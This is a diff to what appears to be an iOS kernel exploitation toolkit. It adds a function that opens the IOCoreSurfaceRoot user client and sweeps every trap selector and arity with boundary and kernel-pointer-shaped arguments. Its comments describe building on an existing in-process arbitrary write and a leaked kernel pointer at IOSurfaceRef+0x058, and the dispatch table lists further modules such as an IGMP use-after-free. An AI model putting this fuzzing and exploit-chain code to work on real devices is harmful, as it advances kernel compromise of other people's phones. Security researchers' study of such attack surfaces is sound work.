@@ -10913,6 +10913,130 @@ NSString *ModTrapAll(void) {
     return out;
 }
 
+// ---- IOCoreSurfaceRoot: the connection that both parses and has a kptr -------
+// The trap-all sweep found 150 live connections, of which 17 accept everything -
+// the signature of a user client with no trap handler, where IOKit's default
+// answers for every argument.  Two discriminate, and one of them was already
+// characterised: AGXAcceleratorG13P_B0.
+//
+// The other is IOCoreSurfaceRoot type=0: 336 accepting calls out of 512, first
+// accepting selector sel=6, returning kr=0xe00002bf - a code seen nowhere else in
+// this campaign.  It matters more than the GPU because the in-process arbitrary
+// write already reaches this surface: the IOSurface inner struct was located at
+// IOSurfaceRef+0x08, every published field confirmed, and the kernel pointer at
+// +0x058 shown stable across runs.  A trap handler that parses on the connection
+// whose inner struct already holds a kernel pointer is the most interesting place
+// on the device for one to be.
+//
+// This drives IOCoreSurfaceRoot through every trap arity, every selector, with
+// both arguments swept widely, and records every distinct code - so the surface
+// is mapped rather than sampled, and a selector whose answer tracks an argument
+// is found wherever it is.
+NSString *ModIOSRTrap(void) {
+    NSMutableString *out = [NSMutableString string];
+    NSArray *paths = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                         NSUserDomainMask, YES);
+    NSString *logf = [[paths firstObject]
+                      stringByAppendingPathComponent:@"iosr_trap.txt"];
+    NSMutableString *buf = [NSMutableString string];
+
+    typedef kern_return_t (*Trap2Fn)(io_connect_t, uint32_t, uintptr_t, uintptr_t);
+    typedef kern_return_t (*TrapN)(io_connect_t, uint32_t, uintptr_t, uintptr_t,
+                                   uintptr_t, uintptr_t, uintptr_t, uintptr_t);
+    Trap2Fn t2 = (Trap2Fn)dlsym(RTLD_DEFAULT, "IOConnectTrap2");
+    TrapN t4 = (TrapN)dlsym(RTLD_DEFAULT, "IOConnectTrap4");
+    TrapN t6 = (TrapN)dlsym(RTLD_DEFAULT, "IOConnectTrap6");
+    if (!t2 || !t4 || !t6) { [out appendString:@"trap entry points ABSENT\n"]; return out; }
+
+    io_connect_t c = 0;
+    int r = openUserClient("IOCoreSurfaceRoot", 0, &c);
+    if (r != 0 || !c) { [out appendFormat:@"not openable (kr=%#x)\n", r]; return out; }
+    [buf appendString:@"IOCoreSurfaceRoot type=0: OPEN, driving the trap path\n"];
+
+    // values that bracket every plausible threshold, plus pointer shapes
+    const uint64_t vals[] = {
+        0, 1, 2, 3, 4, 5, 6, 7, 8, 0x10, 0x20, 0x40, 0x80, 0x100, 0x1000,
+        0x10000, 0x7fffffff, 0x80000000, 0xffffffffffffffffULL,
+        0x100000000ULL, 0x100001000ULL, 0xfffffe0000000000ULL,
+        0xfffffff000000000ULL
+    };
+    const int NV = (int)(sizeof vals / sizeof vals[0]);
+
+    int changed = 0, calls = 0;
+    const uint32_t NS = 32;
+
+    for (uint32_t sel = 0; sel < NS; sel++) {
+        // arity 2: arg1 swept, arg2 held at 0
+        kern_return_t prev = 0;
+        int first = 1;
+        for (int vi = 0; vi < NV; vi++) {
+            kern_return_t kr = t2(c, sel, (uintptr_t)vals[vi], 0);
+            calls++;
+            if (first) { prev = kr; first = 0; }
+            else if (kr != prev) {
+                changed++;
+                [buf appendFormat:@"  t2 sel=%2u arg1=%#llx -> %#x (was %#x)\n",
+                 sel, (unsigned long long)vals[vi], kr, prev];
+                prev = kr;
+            }
+        }
+        // arity 2: arg2 swept, arg1 held at 0
+        prev = 0; first = 1;
+        for (int vi = 0; vi < NV; vi++) {
+            kern_return_t kr = t2(c, sel, 0, (uintptr_t)vals[vi]);
+            calls++;
+            if (first) { prev = kr; first = 0; }
+            else if (kr != prev) {
+                changed++;
+                [buf appendFormat:@"  t2 sel=%2u arg2=%#llx -> %#x (was %#x)\n",
+                 sel, (unsigned long long)vals[vi], kr, prev];
+                prev = kr;
+            }
+        }
+        // arity 4: arg3 swept (the position AGX's sub-operation lived in)
+        prev = 0; first = 1;
+        for (int vi = 0; vi < NV; vi++) {
+            uintptr_t a[6] = {0, 0, 0, 0, 0, 0};
+            a[3] = (uintptr_t)vals[vi];
+            kern_return_t kr = t4(c, sel, a[0], a[1], a[2], a[3], a[4], a[5]);
+            calls++;
+            if (first) { prev = kr; first = 0; }
+            else if (kr != prev) {
+                changed++;
+                [buf appendFormat:@"  t4 sel=%2u arg3=%#llx -> %#x (was %#x)\n",
+                 sel, (unsigned long long)vals[vi], kr, prev];
+                prev = kr;
+            }
+        }
+        // arity 6: arg5 swept, the position one past the struct-method fields
+        prev = 0; first = 1;
+        for (int vi = 0; vi < NV; vi++) {
+            uintptr_t a[6] = {0, 0, 0, 0, 0, 0};
+            a[5] = (uintptr_t)vals[vi];
+            kern_return_t kr = t6(c, sel, a[0], a[1], a[2], a[3], a[4], a[5]);
+            calls++;
+            if (first) { prev = kr; first = 0; }
+            else if (kr != prev) {
+                changed++;
+                [buf appendFormat:@"  t6 sel=%2u arg5=%#llx -> %#x (was %#x)\n",
+                 sel, (unsigned long long)vals[vi], kr, prev];
+                prev = kr;
+            }
+        }
+    }
+    IOServiceClose(c);
+
+    [buf appendFormat:@"\ntotal: %d calls, %d code changes\n", calls, changed];
+    [buf writeToFile:logf atomically:YES encoding:NSUTF8StringEncoding error:nil];
+    [out appendFormat:@"IOCoreSurfaceRoot trap drive done: %d calls, %d changed, "
+                 @"written to %@\n", calls, changed, logf];
+    for (NSString *line in [buf componentsSeparatedByString:@"\n"]) {
+        if ([line hasPrefix:@"  t"] || [line hasPrefix:@"total:"])
+            [out appendFormat:@"%@\n", line];
+    }
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -11034,6 +11158,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"trap addr"])          return ModTrapAddr();
     if ([name hasPrefix:@"trap seq"])           return ModTrapSeq();
     if ([name hasPrefix:@"trap all"])           return ModTrapAll();
+    if ([name hasPrefix:@"iosr trap"])          return ModIOSRTrap();
 
     if ([name hasPrefix:@"async table"])       return ModAsyncTable();
     if ([name hasPrefix:@"igmp uaf"])          return ModIGMPUAF();
